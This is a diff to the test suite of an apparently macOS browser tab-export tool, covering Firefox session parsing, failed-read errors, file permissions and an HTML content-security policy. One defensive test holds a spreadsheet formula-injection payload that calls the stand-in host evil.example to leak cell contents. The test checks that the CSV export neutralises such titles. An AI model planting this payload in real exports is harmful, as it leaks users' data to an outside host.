@@ -47,25 +47,38 @@ def test_firefox_gather_pulls_extras(monkeypatch=None):
                 {"pinned": True, "lastAccessed": 1_700_000_000_000,
                  "entries": [{"title": "Pinned home", "url": "https://home"}]},
                 {"entries": [{"title": "Second", "url": "https://second"}]},
-                {"entries": []},  # no entries -> skipped
+                {"entries": []},  # not restored yet: a row, without a page
+                {"index": 1,      # went Back: showing the first of two
+                 "entries": [{"title": "A", "url": "https://a"},
+                             {"title": "B", "url": "https://b"}]},
             ],
         }],
     }
-    orig_dirs = tabexport.tabcount._firefox_profile_dirs
-    orig_open = tabexport.tabcount._profile_is_open
+    orig_profiles = tabexport.tabcount.active_profiles
     orig_read = tabexport.tabcount._read_firefox_session
+    browser = types.SimpleNamespace(name="Firefox", app_support="Firefox")
     try:
-        tabexport.tabcount._firefox_profile_dirs = lambda app: [fake_profile]
-        tabexport.tabcount._profile_is_open = lambda p: True
+        tabexport.tabcount.active_profiles = lambda app: [fake_profile, fake_profile]
         tabexport.tabcount._read_firefox_session = lambda p: session
-        browser = types.SimpleNamespace(name="Firefox", app_support="Firefox")
         rows = tabexport._firefox_gather(browser)
+        # An unreadable profile must be reported, not left out.
+        tabexport.tabcount._read_firefox_session = lambda p: None
+        try:
+            tabexport._firefox_gather(browser)
+            raise AssertionError("unreadable profile was skipped silently")
+        except tabexport.ExportError:
+            pass
     finally:
-        tabexport.tabcount._firefox_profile_dirs = orig_dirs
-        tabexport.tabcount._profile_is_open = orig_open
+        tabexport.tabcount.active_profiles = orig_profiles
         tabexport.tabcount._read_firefox_session = orig_read
 
-    assert len(rows) == 2                         # empty-entries tab skipped
+    # Two profiles: windows keep distinct numbers, and the export agrees with
+    # the count shown in the menu bar.
+    assert {r.window for r in rows} == {1, 2}
+    assert len(rows) == 2 * tabexport.tabcount._count_session_tabs(session)
+    rows = rows[:4]
+    assert (rows[2].title, rows[2].url) == ("", "")
+    assert rows[3].url == "https://a"
     assert rows[0].pinned == "yes"
     assert rows[0].last_accessed.startswith("20")  # ISO timestamp
     assert rows[1].active == "yes"                 # tab 2 == selected
@@ -122,22 +135,72 @@ def test_csv_footer_disclaimer_does_not_corrupt_the_data():
         assert token in note                                # app info present
 
 
-def test_a_failed_read_raises_instead_of_looking_empty():
-    """Regression for issue #1: a timeout used to return [], which the UI then
-    reported as "no open tabs" — silent data loss. It must raise instead."""
+def _gather_with_reply(gather, reply):
     import types
     orig = tabexport.tabcount._osascript
     try:
-        tabexport.tabcount._osascript = lambda script, timeout=5: (False, "timeout")
-        browser = types.SimpleNamespace(name="Microsoft Edge", method="chromium")
-        for gather in (tabexport._chromium_gather, tabexport._safari_gather):
-            try:
-                gather(browser)
-                raise AssertionError(f"{gather.__name__} silently returned on failure")
-            except tabexport.ExportError:
-                pass
+        tabexport.tabcount._osascript = lambda script, timeout=5: reply
+        return gather(types.SimpleNamespace(name="Edge"), "com.microsoft.edgemac")
     finally:
         tabexport.tabcount._osascript = orig
+
+
+def test_a_failed_read_raises_instead_of_looking_empty():
+    """Regression for issue #1: a timeout used to return [], which the UI then
+    reported as "no open tabs" — silent data loss. It must raise instead."""
+    for gather in (tabexport._chromium_gather, tabexport._safari_gather):
+        for reply in ((False, "timeout"), (False, "error: changing (9001)"),
+                      (True, "garbled")):
+            try:
+                _gather_with_reply(gather, reply)
+                raise AssertionError(f"{gather.__name__} silently accepted {reply}")
+            except tabexport.ExportError:
+                pass
+        # Quitting in the meantime is not a failure.
+        assert _gather_with_reply(gather, (True, "not-running")) == []
+
+
+def test_missing_values_become_empty():
+    reply = "\x1f".join(["1", "2", "2", "normal", "false", "missing value", "missing value"])
+    row, = _gather_with_reply(tabexport._chromium_gather, (True, reply))
+    assert (row.title, row.url, row.active, row.loading) == ("", "", "yes", "no")
+
+
+def test_csv_neutralises_formulas():
+    """Titles come from web pages; a spreadsheet must not execute them (issue #14)."""
+    titles = ['=HYPERLINK("https://evil.example/?"&A1,"x")', "+1", "-5 °C in Madrid",
+              "@SUM(A1)", "\t=1", "Plain = title"]
+    rows = [tabexport.Tab(browser="E", window=1, tab=i, title=x, url="https://a")
+            for i, x in enumerate(titles, 1)]
+    with tempfile.TemporaryDirectory() as d:
+        path = os.path.join(d, "out.csv")
+        tabexport.write_csv(rows, path)
+        with open(path, newline="", encoding="utf-8") as f:
+            got = [r["title"] for r in csv.DictReader(f) if r["url"]]
+    assert got == ["'" + x for x in titles[:5]] + ["Plain = title"]
+
+
+def test_exports_are_private_even_when_overwriting():
+    with tempfile.TemporaryDirectory() as d:
+        for write in (tabexport.write_csv, tabexport.write_html):
+            path = os.path.join(d, write.__name__)
+            open(path, "w").close()
+            os.chmod(path, 0o644)
+            write([], path)
+            assert os.stat(path).st_mode & 0o777 == 0o600
+
+
+def test_html_policy_allows_exactly_our_script():
+    import base64
+    import hashlib
+    with tempfile.TemporaryDirectory() as d:
+        path = os.path.join(d, "out.html")
+        tabexport.write_html([], path)
+        doc = open(path, encoding="utf-8").read()
+    script = doc.split("<script>")[1].split("</script>")[0]
+    digest = base64.b64encode(hashlib.sha256(script.encode()).digest()).decode()
+    assert f"script-src 'sha256-{digest}'" in doc
+    assert "default-src 'none'" in doc
 
 
 def test_applescript_booleans_become_yes_no():
@@ -148,11 +211,7 @@ def test_applescript_booleans_become_yes_no():
 
 
 if __name__ == "__main__":
-    test_csv_roundtrip_has_all_columns()
-    test_firefox_gather_pulls_extras()
-    test_html_export_escapes_and_links_safely()
-    test_html_has_same_columns_as_csv()
-    test_csv_footer_disclaimer_does_not_corrupt_the_data()
-    test_a_failed_read_raises_instead_of_looking_empty()
-    test_applescript_booleans_become_yes_no()
+    for name, fn in list(globals().items()):
+        if name.startswith("test_"):
+            fn()
     print("all tab-export tests passed")
